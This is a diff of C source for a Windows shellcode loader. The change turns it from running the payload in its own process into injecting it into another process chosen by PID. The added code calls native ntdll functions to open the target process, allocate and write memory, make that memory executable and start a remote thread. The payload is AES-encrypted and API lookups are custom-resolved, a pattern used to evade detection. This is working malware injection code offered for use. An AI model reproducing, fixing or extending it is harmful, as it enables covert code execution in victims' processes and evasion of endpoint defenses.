@@ -1,12 +1,18 @@
 #include <stdio.h>
+#include <stdlib.h>
+
+#define WIN32_NO_STATUS
 #include <Windows.h>
+#undef WIN32_NO_STATUS
+
 #include <winternl.h>
-#include <bcrypt.h>
 #include <ntstatus.h>
+#include <bcrypt.h>
 #include "bum.h"
 #include "aes.h"
 
 #pragma comment(lib, "bcrypt.lib")
+
 
 BOOL IsStringEqual(IN LPCWSTR Str1, IN LPCWSTR Str2) {
     if (Str1 == NULL || Str2 == NULL)
@@ -63,56 +69,85 @@ FARPROC CustomGetProcAddress(IN HMODULE hModule, IN LPCSTR LpApiName) {
 }
 
 int main(int argc, char* argv[]) {
-    myVirtualAllocEx pVirtualAllocEx = (myVirtualAllocEx)CustomGetProcAddress(CustomGetModuleHandle(L"kernel32.dll"), "VirtualAllocEx");
-    myVirtualProtectEx pVirtualProtectEx = (myVirtualProtectEx)CustomGetProcAddress(CustomGetModuleHandle(L"kernel32.dll"), "VirtualProtectEx");
-    myCreateThread pCreateThread = (myCreateThread)CustomGetProcAddress(CustomGetModuleHandle(L"kernel32.dll"), "CreateThread");
+    if (argc < 2) {
+        printf("usage: %s <pid>\n", argv[0]);
+        return EXIT_FAILURE;
+    }
 
-    printf("pVirtualAllocEx: 0x%p \n", pVirtualAllocEx);
-    printf("pVirtualProtectEx: 0x%p \n", pVirtualProtectEx);
-    printf("pCreateThread: 0x%p \n", pCreateThread);
+    DWORD PID = (DWORD)atoi(argv[1]);
+    PBYTE  pShellcode = (PBYTE)buf;
+    SIZE_T sShellcode = sizeof(buf);
+    SIZE_T sNumberOfBytesWritten = 0;
+    HANDLE hProcess = NULL;
+    NTSTATUS STATUS = 0;
+    OBJECT_ATTRIBUTES oa = { 0 };
+    oa.Length = sizeof(oa);
+    CLIENT_ID ci = { 0 };
+    ci.UniqueProcess = (HANDLE)(ULONG_PTR)PID;
+    PVOID buffer = NULL;
+    SIZE_T bufferSize = 1000;
+    PULONG NumOfByteWritten;
+    PULONG OLDPROC = 0;
+
+    HANDLE hModule = CustomGetModuleHandle(L"ntdll.dll");
+
+    fnOpenProcess pNtOpenProcess = (fnOpenProcess)GetProcAddress(hModule, "NtOpenProcess");
+    fnNtAllocateVirtualMemory pNtAllocateVirtualMemory = (fnNtAllocateVirtualMemory)GetProcAddress(hModule, "NtAllocateVirtualMemory");
+    fnNtProtectVirtualMemory pNtProtectVirtualMemory = (fnNtProtectVirtualMemory)GetProcAddress(hModule, "NtProtectVirtualMemory");
+    fnNtWriteVirtualMemory pNtWriteVirtualMemory = (fnNtWriteVirtualMemory)GetProcAddress(hModule, "NtWriteVirtualMemory");
+    fnNtCreateThreadEx pNtCreateThreadEx = (fnNtCreateThreadEx)GetProcAddress(hModule, "NtCreateThreadEx");
+
+    printf("pNtOpenProcess: 0x%p \n", pNtOpenProcess);
+    printf("pNtAllocateVirtualMemory: 0x%p \n", pNtAllocateVirtualMemory);
+    printf("pNtWriteVirtualMemory: 0x%p \n", pNtWriteVirtualMemory);
+    printf("pNtProtectVirtualMemory: 0x%p \n", pNtProtectVirtualMemory);
+    printf("pNtCreateThreadEx: 0x%p \n", pNtCreateThreadEx);
 
     PBYTE pPlain = NULL;
     DWORD cbPlain = 0;
 
-    if (!SimpleDecryption(buf, sizeof(buf), pKey, pIv, &pPlain, &cbPlain)) {
-        return -1;
+    STATUS = pNtOpenProcess(&hProcess, PROCESS_ALL_ACCESS, &oa, &ci);
+    if (STATUS != STATUS_SUCCESS) {
+        printf("openprocess failed 0x%08X\n", (unsigned)STATUS);
+        return EXIT_FAILURE;
     }
+    printf("Got handle to process \n");
 
+    if (!SimpleDecryption(buf, sizeof(buf), pKey, pIv, &pPlain, &cbPlain)) {
+        printf("decryption failed\n");
+        return EXIT_FAILURE;
+    }
     printf("[+] Decrypted %lu bytes at 0x%p\n", cbPlain, pPlain);
 
-    LPVOID memwrote = pVirtualAllocEx(GetCurrentProcess(), NULL, cbPlain,
-                                      MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
-    if (!memwrote) {
-        printf("[-] VirtualAllocEx failed\n");
-        HeapFree(GetProcessHeap(), 0, pPlain);
-        getchar();
-        return EXIT_FAILURE;
-    }
-    printf("Wrote at 0x%p\n", memwrote);
+    SIZE_T bytesWritten = 0;
+    ULONG  oldProtect = 0;
+    HANDLE hThread = NULL;
 
-    memcpy(memwrote, pPlain, cbPlain);
+    // size the allocation to the decrypted payload
+    bufferSize = cbPlain;
 
-    printf("[+] First 16 bytes: ");
-    PBYTE pCheck = (PBYTE)memwrote;
-    for (int i = 0; i < 16 && i < (int)cbPlain; i++) {
-        printf("%02X ", pCheck[i]);
-    }
-    printf("\n");
+    STATUS = pNtAllocateVirtualMemory(hProcess, &buffer, 0, &bufferSize,
+        MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (STATUS != STATUS_SUCCESS) { printf("alloc 0x%08X\n", (unsigned)STATUS); return EXIT_FAILURE; }
+    printf("Memory allocated RW at 0x%p \n", buffer);
+
+    // write the DECRYPTED buffer, with the DECRYPTED size
+    STATUS = pNtWriteVirtualMemory(hProcess, buffer, pPlain, cbPlain, &bytesWritten);
+    if (STATUS != STATUS_SUCCESS) { printf("write 0x%08X\n", (unsigned)STATUS); return EXIT_FAILURE; }
+    printf("Wrote %zu bytes to memory\n", bytesWritten);
+
+    // protect the allocated region (bufferSize, not sShellcode)
+    STATUS = pNtProtectVirtualMemory(hProcess, &buffer, &bufferSize,
+        PAGE_EXECUTE_READ, &oldProtect);
+    if (STATUS != STATUS_SUCCESS) { printf("protect 0x%08X\n", (unsigned)STATUS); return EXIT_FAILURE; }
+    printf("Protections flipped RX\n");
+
+    // thread handle needs THREAD_ALL_ACCESS, not GENERIC_WRITE
+    STATUS = pNtCreateThreadEx(&hThread, THREAD_ALL_ACCESS, NULL, hProcess,
+        buffer, NULL, 0, 0, 0, 0, NULL);
+    if (STATUS != STATUS_SUCCESS) { printf("thread 0x%08X\n", (unsigned)STATUS); return EXIT_FAILURE; }
 
     HeapFree(GetProcessHeap(), 0, pPlain);
-
-    DWORD dwOldProtection = 0;
-    pVirtualProtectEx(GetCurrentProcess(), memwrote, cbPlain, PAGE_EXECUTE_READWRITE, &dwOldProtection);
-
-    HANDLE hThread = pCreateThread(NULL, 0, (LPTHREAD_START_ROUTINE)memwrote, NULL, 0, NULL);
-    if (!hThread) {
-        printf("[-] CreateThread failed: %lu\n", GetLastError());
-        getchar();
-        return EXIT_FAILURE;
-    }
-    getchar();
-    printf("[+] Thread started: 0x%p\n", hThread);
-
     WaitForSingleObject(hThread, INFINITE);
 
     getchar();
